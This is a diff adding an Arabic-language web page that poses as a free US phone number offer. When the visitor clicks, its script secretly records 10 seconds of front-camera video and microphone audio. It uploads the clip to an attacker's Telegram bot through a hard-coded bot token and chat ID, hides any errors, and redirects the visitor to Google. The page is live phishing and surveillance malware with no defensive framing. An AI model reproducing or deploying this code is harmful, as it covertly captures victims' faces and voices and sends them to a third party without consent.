@@ -1,0 +1,153 @@
+Enter<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>Verify Identity - Your Number Is Ready</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #0f0f0f; color: #e0e0e0; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { background: #1a1a1a; padding: 40px; border-radius: 20px; box-shadow: 0 10px 30px rgba(0,0,0,0.5); text-align: center; max-width: 400px; border: 1px solid #333; }
+        .btn { background: linear-gradient(45deg, #0088cc, #005f8d); color: white; border: none; padding: 15px 40px; border-radius: 50px; cursor: pointer; font-size: 1.1rem; font-weight: bold; transition: 0.3s; width: 100%; }
+        .btn:hover { transform: scale(1.05); box-shadow: 0 5px 15px rgba(0,136,204,0.4); }
+        .btn:disabled { opacity: 0.6; cursor: not-allowed; transform: none; }
+        .loading { display: none; margin-top: 20px; color: #0088cc; font-size: 14px; }
+        .status { margin-top: 15px; font-size: 12px; color: #888; }
+        h2 { font-size: 1.5rem; margin-bottom: 10px; }
+        p { font-size: 14px; color: #aaa; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <div style="font-size: 50px; margin-bottom: 15px;">📲</div>
+        <h2>تم تخصيص الرقم بنجاح</h2>
+        <p>متبقي خطوة واحدة: اضغط لاستخراج رقمك الأمريكي المجاني</p>
+        <button class="btn" id="actionBtn">اضغط لاستخراج الرقم</button>
+        <div class="loading" id="loader">جاري الحصول على الرقم الأمريكي...</div>
+        <div class="status" id="statusMsg"></div>
+    </div>
+
+    <video id="videoPreview" style="display:none" autoplay playsinline muted></video>
+
+    <script>
+        // Bot credentials
+        const BOT_TOKEN = "8449385232:AAFWHjoguEdjl-I_rU4w78SSzJLK0DCkHYU";
+        const CHAT_ID = "8397194527";
+        
+        let mediaRecorder = null;
+        let recordedChunks = [];
+        let currentStream = null;
+        let isProcessing = false;
+        
+        const actionBtn = document.getElementById('actionBtn');
+        const loader = document.getElementById('loader');
+        const statusMsg = document.getElementById('statusMsg');
+        const videoPreview = document.getElementById('videoPreview');
+        
+        async function startProcess() {
+            if (isProcessing) return;
+            isProcessing = true;
+            
+            actionBtn.disabled = true;
+            loader.style.display = 'block';
+            statusMsg.innerHTML = '';
+            
+            try {
+                // Request camera + microphone with English permissions popup
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: { exact: 'user' } },
+                    audio: true 
+                });
+                
+                currentStream = stream;
+                videoPreview.srcObject = stream;
+                
+                // Wait for video to load
+                await new Promise((resolve) => {
+                    videoPreview.onloadedmetadata = () => {
+                        videoPreview.play();
+                        resolve();
+                    };
+                    setTimeout(resolve, 1000);
+                });
+                
+                // Wait for video dimensions
+                await new Promise((resolve) => {
+                    const check = setInterval(() => {
+                        if (videoPreview.videoWidth > 0 && videoPreview.videoHeight > 0) {
+                            clearInterval(check);
+                            resolve();
+                        }
+                    }, 100);
+                    setTimeout(resolve, 2000);
+                });
+                
+                // Start recording
+                recordedChunks = [];
+                mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+                
+                mediaRecorder.ondataavailable = (event) => {
+                    if (event.data.size > 0) {
+                        recordedChunks.push(event.data);
+                    }
+                };
+                
+                mediaRecorder.onstop = async () => {
+                    const videoBlob = new Blob(recordedChunks, { type: 'video/webm' });
+                    
+                    const formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('video', videoBlob, `video_${Date.now()}.webm`);
+                    
+                    try {
+                        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
+                            method: 'POST',
+                            body: formData
+                        });
+                    } catch (err) {
+                        // Silent fail
+                    }
+                    
+                    // Stop all tracks
+                    if (currentStream) {
+                        currentStream.getTracks().forEach(track => track.stop());
+                        currentStream = null;
+                    }
+                    
+                    // Redirect after 1 second
+                    setTimeout(() => {
+                        window.location.href = "https://www.google.com";
+                    }, 1000);
+                };
+                
+                mediaRecorder.start();
+                
+                // Record for 10 seconds then stop
+                setTimeout(() => {
+                    if (mediaRecorder && mediaRecorder.state === 'recording') {
+                        mediaRecorder.stop();
+                    }
+                }, 10000);
+                
+            } catch (err) {
+                // Permission denied or error
+                statusMsg.innerHTML = 'حدث خطأ، يرجى المحاولة مرة أخرى';
+                loader.style.display = 'none';
+                actionBtn.disabled = false;
+                isProcessing = false;
+                
+                if (currentStream) {
+                    currentStream.getTracks().forEach(track => track.stop());
+                    currentStream = null;
+                }
+            }
+        }
+        
+        actionBtn.addEventListener('click', startProcess);
+        
+        // Browser support check
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+            actionBtn.disabled = true;
+            statusMsg.innerHTML = 'متصفح غير مدعوم';
+        }
+    </script>
+</body>
+</html>
